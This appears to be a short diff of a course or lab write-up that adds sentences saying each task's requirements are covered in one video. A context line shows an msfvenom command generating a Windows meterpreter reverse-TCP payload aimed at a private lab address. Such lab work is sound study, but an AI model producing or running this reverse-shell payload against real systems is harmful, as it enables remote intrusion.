@@ -388,6 +388,8 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 
 <h1> Task 3: Video </h1>
 
+All of the Requirements for Task 3 have been bundled into the one video listed below.
+
 *************************************************************************************************************************************************
 
 
@@ -414,6 +416,8 @@ The easiest compression tool to use, for me, was the basic zip tool using the co
 
 
 <h1> Task 4: Video </h1>
+
+All of the Requirements for Task 4 have been bundled into the one video listed below.
 
 *************************************************************************************************************************************************
 
